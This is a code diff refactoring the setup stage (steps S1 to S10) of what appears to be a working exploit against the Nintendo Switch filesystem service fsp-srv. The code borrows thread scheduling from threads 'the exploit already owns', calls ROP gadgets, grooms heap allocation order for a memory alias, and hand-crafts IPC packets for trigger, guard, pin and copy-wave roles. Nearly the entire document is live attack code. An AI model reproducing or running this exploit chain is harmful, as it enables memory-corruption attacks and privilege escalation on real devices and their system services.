@@ -1,4 +1,7 @@
 import coreRuntime from "../runtime.mjs";
+import {isVerboseLogging, verboseLog} from "../logger.mjs";
+import {formatOpenFootprint} from "../log-format.mjs";
+import {createVmCopyWaveExecutor} from "../helpers/wave-vm.mjs";
 
 const {
     F_Tick,
@@ -19,76 +22,90 @@ const {
     getMountHandle,
     hex32,
     ipcCommit,
+    ipcCommitChecked,
     ipcCreateDirectory,
     ipcCreateFile,
     ipcFreeSpace,
     ipcGetEntryType,
+    ipcDeleteDirectoryRecursivelyChecked,
     normalizedPath,
     openContentStorage,
     openFspSession,
     prepPacket,
+    prepareIpcStorageReadPacket,
+    readAllocationCounters,
     removeScratchTree,
     sendIPC,
     write32,
-    write64,
     write8,
     writeStr,
     writeXDesc
 } = coreRuntime;
 
-// ── Setup steps (S1–S10) ────────────────────────────────────────────────────
+// ----- Setup steps (S1 to S10) -----
 
+/**
+ * S1: take control of how the raw threads the exploit already owns get
+ * scheduled. The worker priorities need 10 contiguous slots under Horizon's limit.
+ */
 export async function borrowRawThreadScheduling() {
-    // S1: Borrow raw-thread scheduling.
     const rawScheduling = borrowThreadScheduling();
 
     if (!rawScheduling) {
         return failedStep("raw-thread-scheduling-unavailable");
     }
 
-    // Discover svcSetThreadCoreMask and check that the priority range
-    // fits all active workers (contiguous priorities from the base).
+    /*
+     * Worker priorities form one contiguous range from this base. Check that the
+     * whole range fits under Horizon's priority limit before any worker starts.
+     */
     if (findSvcSetCoreMask() === 0n) {
         return failedStep("svc-set-core-mask-not-found");
     }
 
-    if (rawScheduling.priority + 12 > 63) {
+    if (rawScheduling.priority + 9 > 63) {
         return failedStep("priority-range-too-narrow",
-                          "base=" + rawScheduling.priority + "; need=13");
+                          "base=" + rawScheduling.priority + "; need=10");
     }
 
     return {ok: true, rawScheduling};
 }
 
+/**
+ * S2: open the fsp-srv root session plus two clones of the save filesystem. The
+ * root session is the one promoted later. A failed clone here leaves the attempt
+ * with no save to work in.
+ */
 export async function openFspSessions({helpers}) {
-    let savedHandle;
-    let temporaryHandle;
-    let pktBuf;
-    let rootSession;
     const handles = {
+        absorberHandle: 0,
         auxiliaryStorageHandle: 0,
         candidateHandle: 0,
         extentTriggerHandle: 0,
+        extraAbsorberHandles: [],
         extraStorages: [],
+        originalCandidateHandle: 0,
         pinHandle: 0,
         rootClones: [],
         saveClones: [],
         storageHandle: 0,
         triggerHandle: 0
     };
-    // S2: Root session + two save clones.
-    rootSession = openFspSession();
+
+    const rootSession = openFspSession();
 
     if (!rootSession) {
         return failedStep("fsp-session-open-failed");
     }
 
-    pktBuf = allocPage(0x2000);
+    const pktBuf = allocPage(0x2000);
+    let savedHandle;
+    let temporaryHandle;
     const cleanupHandles = () => helpers.cleanup({
         ...handles, rootSession, savedHandle, temporaryHandle
     });
 
-    var saveMount = getMountHandle("save");
+    const saveMount = getMountHandle("save");
 
     if (!saveMount) {
         cleanupHandles();
@@ -114,6 +131,11 @@ export async function openFspSessions({helpers}) {
     }};
 }
 
+/**
+ * S3: create the /hole scratch tree, the dirty file and the canary chain. Every
+ * command is guarded, because a half-built /hole is worse than a missing one:
+ * each failure removes the tree before it returns.
+ */
 export async function createScratchTree({
     config,
     helpers,
@@ -121,215 +143,350 @@ export async function createScratchTree({
     savedHandle,
     temporaryHandle
 }) {
-    let SCRATCH_DIR;
-    let abortControlCanonical;
-    let canaryPath;
-    let dirtyFilePath;
-    let segments;
-    let selectedDir;
-    let setupPath;
-    let setupPkt;
     const cleanupHandles = () => helpers.cleanup({
         ...handleResources,
         savedHandle, temporaryHandle
     });
-    // S3: Scratch tree.
-    SCRATCH_DIR = "/hole";
-    dirtyFilePath = SCRATCH_DIR + "/commit_data";
-    canaryPath = normalizedPath(SCRATCH_DIR + "/canary", config.CANARY_LENGTH);
-    selectedDir = SCRATCH_DIR + "/selected";
-    var segmentSalt = Number(call_rop(F_Tick) & 0x1FFFFFFFFFFFn).toString(10);
-    segments = ["S0_" + segmentSalt, "S1_" + segmentSalt, "S2_" + segmentSalt];
-    var markerPath = SCRATCH_DIR + "/" + segments[0] + "/" + segments[1] + "/" + segments[2] + "/SPAN_MARKER";
-
-    var scratchBefore = ipcGetEntryType(savedHandle, SCRATCH_DIR);
-
-    if (scratchBefore.error !== 0x202) {
+    const failScratch = failure => {
+        removeScratchTree(savedHandle, SCRATCH_DIR);
         cleanupHandles();
-        return failedStep("scratch-path-must-be-absent",
-                          "result=" + hex32(scratchBefore.error));
+        return failure;
+    };
+
+    const SCRATCH_DIR = "/hole";
+    const dirtyFilePath = SCRATCH_DIR + "/commit_data";
+    const canaryPath = normalizedPath(SCRATCH_DIR + "/canary", config.CANARY_LENGTH);
+    const selectedDir = SCRATCH_DIR + "/selected";
+    const segmentSalt = Number(call_rop(F_Tick) & 0x1FFFFFFFFFFFn).toString(10);
+    const segments = ["S0_" + segmentSalt, "S1_" + segmentSalt, "S2_" + segmentSalt];
+    const markerPath = SCRATCH_DIR + "/" + segments[0] + "/" + segments[1] + "/" + segments[2] + "/SPAN_MARKER";
+
+    const scratchRecovery = recoverStaleScratchTree(savedHandle, SCRATCH_DIR);
+
+    if (!scratchRecovery.ok) {
+        return failScratch(failedStep(scratchRecovery.failureReason,
+                                      scratchRecovery.failureDetail));
     }
 
-    var spaceBefore = ipcFreeSpace(savedHandle, "/");
-
-    if (spaceBefore.error !== 0 || spaceBefore.bytes <= config.DIRTY_FILE_SIZE + 0x500000) {
-        cleanupHandles();
-        return failedStep("insufficient-save-free-space",
-                          "result=" + hex32(spaceBefore.error) + "; bytes=" +
-            spaceBefore.bytes + "; requiredMoreThan=" +
-            (config.DIRTY_FILE_SIZE + 0x500000));
+    if (scratchRecovery.removed) {
+        await log("Removed stale /hole from the previous run and verified the commit.");
     }
 
-    var scratchRootResult = ipcCreateDirectory(savedHandle, SCRATCH_DIR);
-    var scratchCommitResult = null;
+    const freeSpace = ipcFreeSpace(savedHandle, "/");
+    const requiredBytes = config.DIRTY_FILE_SIZE + 0x500000;
 
-    if (scratchRootResult === 0) {
-        scratchCommitResult = ipcCommit(savedHandle);
+    if (freeSpace.error !== 0 || freeSpace.bytes <= requiredBytes) {
+        return failScratch(failedStep("insufficient-save-free-space",
+                                      "result=" + hex32(freeSpace.error) + "; bytes=" +
+            freeSpace.bytes + "; requiredMoreThan=" + requiredBytes));
     }
 
-    if (scratchRootResult !== 0 || scratchCommitResult !== 0) {
-        removeScratchTree(savedHandle, SCRATCH_DIR); cleanupHandles();
-        return failedStep("scratch-root-create-or-commit-failed",
-                          "create=" + hex32(scratchRootResult) + "; commit=" +
-            (scratchCommitResult === null ? "not-run" :
-                hex32(scratchCommitResult)));
+    const scratchRootFailure = createScratchRoot(savedHandle, SCRATCH_DIR);
+
+    if (scratchRootFailure) {
+        return failScratch(scratchRootFailure);
     }
 
-    var dirtyFileResult = ipcCreateFile(savedHandle, dirtyFilePath,
-                                        config.DIRTY_FILE_SIZE);
+    const dirtyFileResult = ipcCreateFile(savedHandle, dirtyFilePath,
+                                          config.DIRTY_FILE_SIZE);
 
     if (dirtyFileResult !== 0) {
-        removeScratchTree(savedHandle, SCRATCH_DIR); cleanupHandles();
-        return failedStep("dirty-file-create-failed",
-                          "result=" + hex32(dirtyFileResult));
+        return failScratch(failedStep("dirty-file-create-failed",
+                                      "result=" + hex32(dirtyFileResult)));
     }
 
-    // Canary chain.
-    var canaryParts = canaryPath.slice(1).split("/");
-    var canaryOk = true;
-    var canaryDirectories = 0;
-    var canaryMkdirFailure = null;
-    for (var i = 2; i < canaryParts.length; i++) {
-        var rc = ipcCreateDirectory(savedHandle, "/" + canaryParts.slice(0, i).join("/"));
+    const canaryFailure = createCanaryChain(savedHandle, canaryPath);
 
-        if (rc !== 0 && (rc & 0x3FFFFF) !== 0x402) {
-            canaryOk = false;
-            canaryMkdirFailure = {index: i, pathLength: canaryParts
-                .slice(0, i).join("/").length + 1, result: rc};
+    if (canaryFailure) {
+        return failScratch(canaryFailure);
+    }
+
+    const abortControl = sendAbortControl(savedHandle);
+
+    if (!abortControl.ok) {
+        return failScratch(abortControl);
+    }
+
+    const selectedDirectoryResult = ipcCreateDirectory(savedHandle, selectedDir);
+
+    if (selectedDirectoryResult !== 0) {
+        return failScratch(failedStep("selected-directory-create-failed",
+                                      "result=" + hex32(selectedDirectoryResult)));
+    }
+
+    const spanFailure = createSpanTree(temporaryHandle, SCRATCH_DIR, segments, markerPath);
+
+    if (spanFailure) {
+        return failScratch(spanFailure);
+    }
+
+    const scratchTreeCommitFailure = commitScratchTree(savedHandle);
+
+    if (scratchTreeCommitFailure) {
+        return failScratch(scratchTreeCommitFailure);
+    }
+
+    return {ok: true, SCRATCH_DIR, abortControlCanonical: abortControl.abortControlCanonical,
+        canaryPath, dirtyFilePath, segments, selectedDir,
+        setupPath: abortControl.setupPath, setupPkt: abortControl.setupPkt};
+}
+
+/**
+ * Remove a stale scratch directory before an attempt, returning success only after
+ * the deletion is committed and a follow-up lookup confirms absence.
+ */
+export function recoverStaleScratchTree(savedHandle, scratchDir) {
+    const initial = ipcGetEntryType(savedHandle, scratchDir);
+
+    if (initial.error === 0x202) {
+        return {ok: true, removed: false};
+    }
+
+    if (initial.error !== 0) {
+        return {ok: false, removed: false, failureReason: "scratch-path-check-failed",
+            failureDetail: "result=" + hex32(initial.error)};
+    }
+
+    if (initial.type !== 0) {
+        return {ok: false, removed: false, failureReason: "scratch-path-is-not-a-directory",
+            failureDetail: "type=" + initial.type};
+    }
+
+    const deletion = ipcDeleteDirectoryRecursivelyChecked(savedHandle, scratchDir);
+
+    if (deletion.transport !== 0 || deletion.result !== 0) {
+        return {ok: false, removed: false, failureReason: "stale-scratch-delete-failed",
+            failureDetail: "transport=" + hex32(deletion.transport) +
+                "; result=" + hex32(deletion.result)};
+    }
+
+    const commit = ipcCommitChecked(savedHandle);
+
+    if (commit.transport !== 0 || commit.result !== 0) {
+        return {ok: false, removed: false, failureReason: "stale-scratch-commit-failed",
+            failureDetail: "transport=" + hex32(commit.transport) +
+                "; result=" + hex32(commit.result)};
+    }
+
+    const verification = ipcGetEntryType(savedHandle, scratchDir);
+
+    if (verification.error !== 0x202) {
+        return {ok: false, removed: false, failureReason: "stale-scratch-absence-unverified",
+            failureDetail: "result=" + hex32(verification.error)};
+    }
+
+    return {ok: true, removed: true};
+}
+
+/** Create /hole on the save and commit it, so the tree exists on the media before the dirty writes start. */
+function createScratchRoot(savedHandle, SCRATCH_DIR) {
+    const createResult = ipcCreateDirectory(savedHandle, SCRATCH_DIR);
+    let commitResult = null;
+
+    if (createResult === 0) {
+        commitResult = ipcCommit(savedHandle);
+    }
+
+    if (createResult === 0 && commitResult === 0) {
+        return null;
+    }
+
+    let commitDetail = "not-run";
+
+    if (commitResult !== null) {
+        commitDetail = hex32(commitResult);
+    }
+
+    return failedStep("scratch-root-create-or-commit-failed",
+                      "create=" + hex32(createResult) + "; commit=" + commitDetail);
+}
+
+/** Create the canary path one directory at a time, then the file at the end of it. */
+function createCanaryChain(savedHandle, canaryPath) {
+    const canaryParts = canaryPath.slice(1).split("/");
+    let directories = 0;
+    let mkdirFailure = null;
+
+    for (let i = 2; i < canaryParts.length; i++) {
+        const result = ipcCreateDirectory(savedHandle, "/" + canaryParts.slice(0, i).join("/"));
+
+        /*
+         * 0x402 means the directory is already there. An earlier attempt can
+         * leave part of the chain behind, and that is no failure.
+         */
+        if (result !== 0 && (result & 0x3FFFFF) !== 0x402) {
+            mkdirFailure = {index: i, pathLength: canaryParts
+                .slice(0, i).join("/").length + 1, result};
             break;
         }
 
-        canaryDirectories++;
-    }
-    var canaryCreateResult = 0xFFFFFFFF;
-
-    if (canaryOk) {
-        canaryCreateResult = ipcCreateFile(savedHandle, canaryPath, 1);
+        directories++;
     }
 
-    if (!canaryOk || canaryCreateResult !== 0) {
-        removeScratchTree(savedHandle, SCRATCH_DIR); cleanupHandles();
-        return failedStep("canary-chain-create-failed",
-                          "pathLen=" + canaryPath.length + "; dirs=" +
-            canaryDirectories + "/" + (canaryParts.length - 2) +
-            (canaryMkdirFailure ? "; mkdirAt=" + canaryMkdirFailure.index + "; mkdirLen=" + canaryMkdirFailure.pathLength +
-                "; mkdirResult=" + hex32(canaryMkdirFailure.result) : "") + "; create=" + hex32(canaryCreateResult));
+    const createResult = mkdirFailure
+        ? 0xFFFFFFFF
+        : ipcCreateFile(savedHandle, canaryPath, 1);
+
+    if (!mkdirFailure && createResult === 0) {
+        return null;
     }
 
-    // Empty-path abort control result.
-    setupPkt = allocPage(0x2000);
-    setupPath = allocPage(0x1000);
+    let failureDetail = "pathLen=" + canaryPath.length + "; dirs=" +
+        directories + "/" + (canaryParts.length - 2);
+
+    if (mkdirFailure) {
+        failureDetail += "; mkdirAt=" + mkdirFailure.index +
+            "; mkdirLen=" + mkdirFailure.pathLength +
+            "; mkdirResult=" + hex32(mkdirFailure.result);
+    }
+
+    return failedStep("canary-chain-create-failed",
+                      failureDetail + "; create=" + hex32(createResult));
+}
+
+/**
+ * Send one request with an empty path. Its canonical result becomes the
+ * reference the copy waves compare their own replies against.
+ */
+function sendAbortControl(savedHandle) {
+    const setupPkt = allocPage(0x2000);
+    const setupPath = allocPage(0x1000);
+
     write8(setupPath, 0n);
     prepPacket(setupPkt, (4 | (1 << 16)) >>> 0, 8, []);
     writeXDesc(setupPkt, 8, setupPath, 1);
     write32(setupPkt + 0x10n, 0x49434653n);
     write32(setupPkt + 0x18n, 7n);
-    var abortTransport = Number(sendIPC(savedHandle, setupPkt)) >>> 0;
+
+    const abortTransport = Number(sendIPC(savedHandle, setupPkt)) >>> 0;
 
     if (abortTransport !== 0) {
-        removeScratchTree(savedHandle, SCRATCH_DIR); cleanupHandles();
         return failedStep("abort-control-transport-failed",
                           "transport=" + hex32(abortTransport));
     }
 
-    abortControlCanonical = cmifReply(setupPkt).result & 0x3FFFFF;
+    return {
+        ok: true,
+        abortControlCanonical: cmifReply(setupPkt).result & 0x3FFFFF,
+        setupPath,
+        setupPkt
+    };
+}
 
-    // Selected directory and SPAN tree via temporary.
-    var selectedDirectoryResult = ipcCreateDirectory(savedHandle, selectedDir);
+/** Build the nested S0/S1/S2 chain on the temporary save, then drop the marker inside it. */
+function createSpanTree(temporaryHandle, SCRATCH_DIR, segments, markerPath) {
+    let running = SCRATCH_DIR;
 
-    if (selectedDirectoryResult !== 0) {
-        removeScratchTree(savedHandle, SCRATCH_DIR); cleanupHandles();
-        return failedStep("selected-directory-create-failed",
-                          "result=" + hex32(selectedDirectoryResult));
-    }
-
-    var running = SCRATCH_DIR;
-    for (var i = 0; i < segments.length; i++) {
+    for (let i = 0; i < segments.length; i++) {
         running += "/" + segments[i];
-        var spanDirectoryResult = ipcCreateDirectory(temporaryHandle, running);
+        const spanDirectoryResult = ipcCreateDirectory(temporaryHandle, running);
 
         if (spanDirectoryResult !== 0) {
-            removeScratchTree(savedHandle, SCRATCH_DIR); cleanupHandles();
             return failedStep("span-directory-create-failed",
                               "index=" + i + "; result=" + hex32(spanDirectoryResult));
         }
     }
-    var spanMarkerResult = ipcCreateFile(temporaryHandle, markerPath, 1);
+
+    const spanMarkerResult = ipcCreateFile(temporaryHandle, markerPath, 1);
 
     if (spanMarkerResult !== 0) {
-        removeScratchTree(savedHandle, SCRATCH_DIR); cleanupHandles();
         return failedStep("span-marker-create-failed",
                           "result=" + hex32(spanMarkerResult));
     }
 
-    // Commit the full scratch tree so its metadata is no longer dirty
-    // when writeDirtyData adds DIRTY_FILE_SIZE bytes before each wave.
-    // Without this, metadata from the files above sits on top of the
-    // dirty write and can push total outstanding bytes past the BC save
-    // dirty cap (~8 MiB), poisoning the FS session.
-    var scratchTreeCommitResult = ipcCommit(savedHandle);
-
-    if (scratchTreeCommitResult !== 0) {
-        removeScratchTree(savedHandle, SCRATCH_DIR); cleanupHandles();
-        return failedStep("scratch-tree-commit-failed",
-                          "result=" + hex32(scratchTreeCommitResult));
-    }
-
-    return {ok: true, SCRATCH_DIR, abortControlCanonical, canaryPath,
-        canaryDirectories, canaryCreateResult, dirtyFilePath, segments,
-        selectedDir, setupPath, setupPkt};
+    return null;
 }
 
+/*
+ * Commit the scratch-tree metadata before any wave adds its DIRTY_FILE_SIZE
+ * bytes. Left dirty, that metadata can push the BC save past its roughly 8 MiB
+ * outstanding-dirty cap, which poisons the filesystem session.
+ */
+function commitScratchTree(savedHandle) {
+    const commitResult = ipcCommit(savedHandle);
+
+    if (commitResult !== 0) {
+        return failedStep("scratch-tree-commit-failed",
+                          "result=" + hex32(commitResult));
+    }
+
+    return null;
+}
+
+/**
+ * S4: open the primary IStorage and its clones. Six save clones and four root
+ * clones fill the worker slots, so the wave layout fixes the count.
+ *
+ * `extraSaveClones` adds one save clone per guard the dose borrows from a path slot. The path
+ * slots send on root clones, and a rename issued there acts on the wrong mount: the request is
+ * rejected before it reaches the save directory.
+ */
 export async function openStorageAndClones({
     helpers,
     handleResources,
     SCRATCH_DIR,
+    pktBuf,
     rootSession,
-    savedHandle
+    savedHandle,
+    extraSaveClones = 0
 }) {
-    let storageHandle;
     const saveClones = [];
     const rootClones = [];
+
+    /*
+     * Counter 3 steps by whole pages, so a content storage that needs a fresh 0x600 slab
+     * shows up here as a page-sized step. This is the first of the four opens, and the one
+     * the copy phase inherits its slab layout from. The counters cost two extra IPC calls,
+     * so the trace stays off outside a verbose run.
+     */
+    const traceOpen = isVerboseLogging();
+    const countersBefore = traceOpen ? readAllocationCounters(rootSession, pktBuf) : null;
+    const storageHandle = openContentStorage(rootSession);
+    const countersAfter = traceOpen ? readAllocationCounters(rootSession, pktBuf) : null;
+
+    if (isVerboseLogging()) {
+        await verboseLog("OPEN: label=storage" + formatOpenFootprint(countersBefore, countersAfter));
+    }
+
     const cleanupHandles = () => helpers.cleanup({
         ...handleResources,
         storageHandle, saveClones, rootClones
     });
-    // S4: Primary IStorage + clones.
-    storageHandle = openContentStorage(rootSession);
 
     if (!storageHandle) {
-        removeScratchTree(savedHandle, SCRATCH_DIR); cleanupHandles();
+        removeScratchTree(savedHandle, SCRATCH_DIR);
+        cleanupHandles();
         return failedStep("primary-storage-open-failed");
     }
 
-    for (var i = 0; i < 6; i++) {
-        var h = cloneFsSession(savedHandle);
+    const saveCloneCount = 6 + Math.max(0, Number(extraSaveClones) | 0);
 
-        if (!h) {
+    for (let i = 0; i < saveCloneCount; i++) {
+        const handle = cloneFsSession(savedHandle);
+
+        if (!handle) {
             removeScratchTree(savedHandle, SCRATCH_DIR);
             cleanupHandles();
             return failedStep("save-filesystem-clone-failed",
                               "index=" + i);
         }
 
-        saveClones.push(h);
+        saveClones.push(handle);
     }
-    for (var i = 0; i < 4; i++) {
-        var h = cloneFsSession(rootSession);
+    const rootClone = cloneFsSession(rootSession);
 
-        if (!h) {
-            removeScratchTree(savedHandle, SCRATCH_DIR);
-            cleanupHandles();
-            return failedStep("root-filesystem-clone-failed",
-                              "index=" + i);
-        }
-
-        rootClones.push(h);
+    if (!rootClone) {
+        removeScratchTree(savedHandle, SCRATCH_DIR);
+        cleanupHandles();
+        return failedStep("root-filesystem-clone-failed", "index=0");
     }
+
+    rootClones.push(rootClone);
 
     return {ok: true, rootClones, saveClones, storageHandle};
 }
 
+/** S5: clone the two handles the trigger packets send through. */
 export async function openTriggerHandles({
     helpers,
     handleResources,
@@ -337,18 +494,16 @@ export async function openTriggerHandles({
     savedHandle,
     temporaryHandle
 }) {
-    let triggerHandle;
-    let extentTriggerHandle;
+    const triggerHandle = cloneFsSession(savedHandle);
+    const extentTriggerHandle = cloneFsSession(temporaryHandle);
     const cleanupHandles = () => helpers.cleanup({
         ...handleResources,
         triggerHandle, extentTriggerHandle
     });
-    // S5: Trigger handles.
-    triggerHandle = cloneFsSession(savedHandle);
-    extentTriggerHandle = cloneFsSession(temporaryHandle);
 
     if (!triggerHandle || !extentTriggerHandle) {
-        removeScratchTree(savedHandle, SCRATCH_DIR); cleanupHandles();
+        removeScratchTree(savedHandle, SCRATCH_DIR);
+        cleanupHandles();
         return failedStep("trigger-handle-clone-failed",
                           "trigger=" + Boolean(triggerHandle) + "; extent=" +
             Boolean(extentTriggerHandle));
@@ -357,112 +512,73 @@ export async function openTriggerHandles({
     return {ok: true, extentTriggerHandle, triggerHandle};
 }
 
+/**
+ * S6: allocate the packet and path buffers. Their allocation order is part of
+ * the heap layout the alias depends on, so never sort them or batch them together.
+ */
 export function allocatePacketBuffers({
-    config,
     SCRATCH_DIR,
     canaryPath
 }) {
-    let canaryBufMem;
-    let extentTotal;
-    let fillerBuf0;
-    let fillerBuf1;
-    let fillerDst;
-    let fillerSrc;
-    let fragmentBufs;
-    let guardBuf0;
-    let guardBuf1;
-    let guardPath;
-    let guardPathC;
-    let triggerBuf;
-    // S6: Packet buffers.
-    extentTotal = config.EXTENT_SIZE + 1;
-    triggerBuf = allocPage(0x2000);
-    fragmentBufs = [];
-    for (var i = 0; i < 4; i++) {
-        fragmentBufs.push(allocPage(0x2000));
-    }
+    const triggerBuf = allocPage(0x2000);
+    const fragmentBufs = [allocPage(0x2000)];
 
-    canaryBufMem = allocPage(0x1000);
+    const canaryBufMem = allocPage(0x1000);
     writeStr(canaryBufMem, canaryPath);
 
-    guardPath = normalizedPath(SCRATCH_DIR + "/absent", 0x300);
-    guardPathC = guardPath.slice(0, -1) + "C";
-    guardBuf0 = allocPage(0x1000);
-    guardBuf1 = allocPage(0x1000);
+    const guardPath = normalizedPath(SCRATCH_DIR + "/absent", 0x300);
+    const guardPathC = guardPath.slice(0, -1) + "C";
+    const guardBuf0 = allocPage(0x1000);
+    const guardBuf1 = allocPage(0x1000);
     writeStr(guardBuf0, guardPath);
     writeStr(guardBuf1, guardPathC);
 
-    fillerSrc = "/NS2_SRC00000000";
-    fillerDst = normalizedPath(SCRATCH_DIR + "/page_absent", 0x7EF);
-    fillerBuf0 = allocPage(0x1000);
-    fillerBuf1 = allocPage(0x1000);
-    writeStr(fillerBuf0, fillerSrc);
-    writeStr(fillerBuf1, fillerDst);
-
-    return {ok: true, canaryBufMem, extentTotal, fillerBuf0, fillerBuf1,
-        fillerDst, fillerSrc, fragmentBufs, guardBuf0, guardBuf1, guardPath,
+    return {ok: true, canaryBufMem, fragmentBufs, guardBuf0, guardBuf1, guardPath,
         guardPathC, triggerBuf};
 }
 
+/**
+ * S7: build one packet per launched role. A packet's index in `REQ` is its worker slot,
+ * so each one is written in place; the three unused slots stay empty.
+ */
 export function buildIpcRequests({
     config,
     canaryBufMem,
     canaryPath,
-    fillerBuf0,
-    fillerBuf1,
     fragmentBufs,
     guardBuf0,
     guardBuf1,
     triggerBuf
 }) {
-    let REQ;
-    let clearPkt;
-    let pinPkt;
-    let prePkt;
-    // S7: IPC request packets.
-    REQ = [];
-    for (var i = 0; i < 13; i++) {
-        REQ.push(allocPage(0x2000));
+    const REQ = [];
+
+    const guardRoles = config.GUARD_ROLES;
+    const activeRoles = config.workerRoles.slice().sort((a, b) => a - b);
+
+    for (const role of activeRoles) {
+        REQ[role] = allocPage(0x2000);
     }
 
     // Role 0: Commit (cmd 10)
     prepPacket(REQ[0], 4, 8, [[16, 0x49434653], [24, 10]]);
 
-    // Role 1: IStorage::Read (cmd 0) with B descriptor
-    var bottleneckRecv = allocPage(config.WAVE_READ_SIZE + 0x2000);
-    prepPacket(REQ[1], (4 | (1 << 24)) >>> 0, 0x0C, []);
-    write32(REQ[1] + 8n, BigInt(config.WAVE_READ_SIZE));
-    write32(REQ[1] + 12n, BigInt(Number(bottleneckRecv & 0xFFFFFFFFn)));
-    write32(REQ[1] + 16n, BigInt(((1 | (Number((bottleneckRecv >> 36n) & 7n) << 2) |
-        (Number((bottleneckRecv >> 32n) & 15n) << 28)) >>> 0)));
-    write32(REQ[1] + 0x20n, 0x49434653n);
-    write32(REQ[1] + 0x28n, 0n);
-    write64(REQ[1] + 0x30n, 0n);
-    write64(REQ[1] + 0x38n, BigInt(config.WAVE_READ_SIZE));
+    // W1's IStorage::Read receives WAVE_READ_SIZE bytes through this B descriptor.
+    const bottleneckRecv = allocPage(config.WAVE_READ_SIZE + 0x2000);
+    prepareIpcStorageReadPacket(REQ[1], 0, config.WAVE_READ_SIZE, bottleneckRecv);
 
-    // Roles 2-5: fragment cmd 1002
-    for (var i = 0; i < 4; i++) {
-        prepPacket(REQ[2 + i], (4 | (1 << 16)) >>> 0, 8,
-                   [[16, 0x49434653], [24, 1002]]);
-        writeXDesc(REQ[2 + i], 8, fragmentBufs[i], config.SLOT_SIZE);
-    }
+    // Role 2: the one path fragment (cmd 1002)
+    prepPacket(REQ[2], (4 | (1 << 16)) >>> 0, 8,
+               [[16, 0x49434653], [24, 1002]]);
+    writeXDesc(REQ[2], 8, fragmentBufs[0], config.SLOT_SIZE);
 
     // Role 6: canary GetEntryType (cmd 7)
     prepPacket(REQ[6], (4 | (1 << 16)) >>> 0, 8, [[16, 0x49434653], [24, 7]]);
     writeXDesc(REQ[6], 8, canaryBufMem, canaryPath.length + 1);
 
-    // Roles 7-8: filler RenameFile (cmd 5)
-    for (var idx = 7; idx <= 8; idx++) {
-        prepPacket(REQ[idx], (4 | (2 << 16)) >>> 0, 8,
-                   [[32, 0x49434653], [40, 5]]);
-        writeXDesc(REQ[idx], 8, fillerBuf0, 16);
-        writeXDesc(REQ[idx], 16, fillerBuf1, 0x7F0, 1);
-    }
-
     // Role 9 support packets: pin, clear, pre-release
-    pinPkt = allocPage(0x2000);
-    clearPkt = allocPage(0x2000);
-    prePkt = allocPage(0x2000);
+    const pinPkt = allocPage(0x2000);
+    const clearPkt = allocPage(0x2000);
+    const prePkt = allocPage(0x2000);
     prepPacket(pinPkt, 4, 8, [[16, 0x49434653], [24, 200]]);
     write32(pinPkt, 6n); write32(pinPkt + 20n, 1n); write32(pinPkt + 28n, 9n);
     prepPacket(clearPkt, 4, 8, [[16, 0x49434653], [24, 1009]]);
@@ -476,15 +592,15 @@ export function buildIpcRequests({
     write32(REQ[9] + 20n, 0n);
     write32(REQ[9] + 28n, 0n);
 
-    // Roles 10-11: guard RenameFile (cmd 5)
-    prepPacket(REQ[10], (4 | (2 << 16)) >>> 0, 8,
-               [[32, 0x49434653], [40, 5]]);
-    writeXDesc(REQ[10], 8, guardBuf0, 0x301);
-    writeXDesc(REQ[10], 16, guardBuf1, 0x301, 1);
-    prepPacket(REQ[11], (4 | (2 << 16)) >>> 0, 8,
-               [[32, 0x49434653], [40, 5]]);
-    writeXDesc(REQ[11], 8, guardBuf0, 0x301);
-    writeXDesc(REQ[11], 16, guardBuf1, 0x301, 1);
+    // Guard RenameFile (cmd 5): every role in the dose, in list order.
+
+    for (const role of guardRoles) {
+        prepPacket(REQ[role], (4 | (2 << 16)) >>> 0, 8,
+                   [[32, 0x49434653], [40, 5]]);
+        writeXDesc(REQ[role], 8, guardBuf0, 0x301);
+        writeXDesc(REQ[role], 16, guardBuf1, 0x301, 1);
+
+    }
 
     // Role 12: trigger GetEntryType (cmd 7)
     prepPacket(REQ[12], (4 | (1 << 16)) >>> 0, 8,
@@ -494,15 +610,17 @@ export function buildIpcRequests({
     return {ok: true, REQ, clearPkt, pinPkt, prePkt};
 }
 
+/**
+ * S8: prove that the guard path pair resolves as absent, then open the
+ * auxiliary storage the alias copy uses.
+ */
 export async function checkPathPair({
-    config,
     helpers,
     handleResources,
     SCRATCH_DIR,
-    fillerDst,
-    fillerSrc,
     guardPath,
     guardPathC,
+    pktBuf,
     rootSession,
     savedHandle
 }) {
@@ -511,56 +629,61 @@ export async function checkPathPair({
         ...handleResources,
         auxiliaryStorageHandle
     });
-    // S8: Path-pair control.
-    var fillersActive = config.workerRoles.indexOf(7) >= 0 ||
-        config.workerRoles.indexOf(8) >= 0;
-    var fillerControlOk = true;
 
-    if (fillersActive) {
-        var fillerControl = await helpers.checkPathPairQuiet(fillerSrc, 16, fillerDst, 0x7F0,
-                                                             {savedHandle, returnDiagnostics: true});
-        fillerControlOk = fillerControl.ok;
+    const guardControl = await helpers.checkPathPairQuiet(guardPath, 0x301, guardPathC, 0x301,
+                                                          {savedHandle, returnDiagnostics: true});
+
+    if (!guardControl.ok) {
+        removeScratchTree(savedHandle, SCRATCH_DIR);
+        cleanupHandles();
+        return failedStep("path-pair-control-failed", "guard=false");
     }
 
-    var guardControl = fillerControlOk
-        ? await helpers.checkPathPairQuiet(guardPath, 0x301, guardPathC, 0x301,
-                                           {savedHandle, returnDiagnostics: true})
-        : null;
-    var guardControlOk = guardControl ? guardControl.ok : null;
-    var controlOk = Boolean(fillerControlOk && guardControlOk);
-
-    if (!controlOk) {
-        removeScratchTree(savedHandle, SCRATCH_DIR); cleanupHandles();
-        return failedStep("path-pair-control-failed",
-                          "filler=" + Boolean(fillerControlOk) + "; guard=" +
-            (guardControlOk === null ? "not-run" : Boolean(guardControlOk)));
-    }
-
-    // Auxiliary IStorage.
+    const traceAuxiliary = isVerboseLogging();
+    const auxiliaryBefore = traceAuxiliary ? readAllocationCounters(rootSession, pktBuf) : null;
     auxiliaryStorageHandle = openContentStorage(rootSession);
+    const auxiliaryAfter = traceAuxiliary ? readAllocationCounters(rootSession, pktBuf) : null;
+
+    if (isVerboseLogging()) {
+        await verboseLog("OPEN: label=auxiliary" + formatOpenFootprint(auxiliaryBefore, auxiliaryAfter));
+    }
+
 
     if (!auxiliaryStorageHandle) {
-        removeScratchTree(savedHandle, SCRATCH_DIR); cleanupHandles();
+        removeScratchTree(savedHandle, SCRATCH_DIR);
+        cleanupHandles();
         return failedStep("auxiliary-storage-open-failed");
     }
 
     return {ok: true, auxiliaryStorageHandle};
 }
 
+/**
+ * S9: stamp every packet with the CMIF context id its service expects. Role 9
+ * carries no object, so it stays untouched.
+ */
 export function applyCmifContexts({
     REQ,
